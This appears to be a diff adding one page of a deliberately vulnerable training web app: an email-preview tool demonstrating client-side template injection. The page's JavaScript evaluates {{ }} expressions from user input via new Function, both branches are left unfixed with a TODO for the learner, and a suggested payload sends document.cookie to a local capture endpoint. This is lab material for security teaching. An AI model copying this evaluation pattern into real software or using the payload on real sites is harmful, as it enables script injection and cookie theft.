@@ -1,0 +1,70 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Email Preview &mdash; Legacy Admin Tool</title>
+  <link rel="stylesheet" href="css/style.css">
+</head>
+<body>
+  <div class="topbar"><a href="index.html">&larr; Legacy Admin Tools</a></div>
+  <div class="wrap">
+    <h1>Preview a "thank you for your review" email</h1>
+    <div id="flagbar"></div>
+    <div class="box">
+      <h3>Attack #12 &mdash; Client-Side Template Injection</h3>
+      <p class="muted">
+        Paste a review's text below. The VULNERABLE path treats your text as a
+        <b>template</b> and evaluates any <code>{{ expression }}</code> it finds in it as
+        live JavaScript -- not just as data dropped into a template.
+      </p>
+      <p class="muted">Try: <code>Thanks for staying! {{fetch('http://localhost:4000/capture?attack=csti&cookie='+document.cookie)}}</code></p>
+      <textarea id="input" rows="3">Thanks for staying with us!</textarea>
+      <button id="run">Render preview</button>
+    </div>
+    <div class="box">
+      <h3>Rendered email</h3>
+      <div id="output"></div>
+    </div>
+  </div>
+
+  <script src="js/jquery-3.6.0.min.js"></script>
+  <script src="js/config.js"></script>
+  <script>
+    loadFlags(function (isVulnerable) {
+      $('#flagbar').html('<div class="flagbar">csti: ' + (isVulnerable('csti') ? 'VULNERABLE' : 'fixed') + '</div>');
+
+      $('#run').on('click', function () {
+        var text = $('#input').val();
+        var vulnerable = isVulnerable('csti');
+
+        if (vulnerable) {
+          // VULNERABLE: the user's own text is the TEMPLATE, not just data.
+          // Any {{ ... }} inside it is evaluated as a live JS expression.
+          var rendered = text.replace(/\{\{(.*?)\}\}/g, function (_, expr) {
+            try {
+              return new Function('return (' + expr + ')')();
+            } catch (e) {
+              return '[template error]';
+            }
+          });
+          $('#output').html('<p>' + rendered + '</p>');
+        } else {
+          // TODO(you): fix for Client-Side Template Injection (#12). Stop
+          // treating user text as a template at all -- the review text is
+          // DATA, never code to evaluate. Render it as plain text inside a
+          // fixed, developer-authored template instead. For now this still
+          // evaluates {{ }} expressions, same as the vulnerable path.
+          var rendered = text.replace(/\{\{(.*?)\}\}/g, function (_, expr) {
+            try {
+              return new Function('return (' + expr + ')')();
+            } catch (e) {
+              return '[template error]';
+            }
+          });
+          $('#output').html('<p>' + rendered + '</p>');
+        }
+      });
+    });
+  </script>
+</body>
+</html>
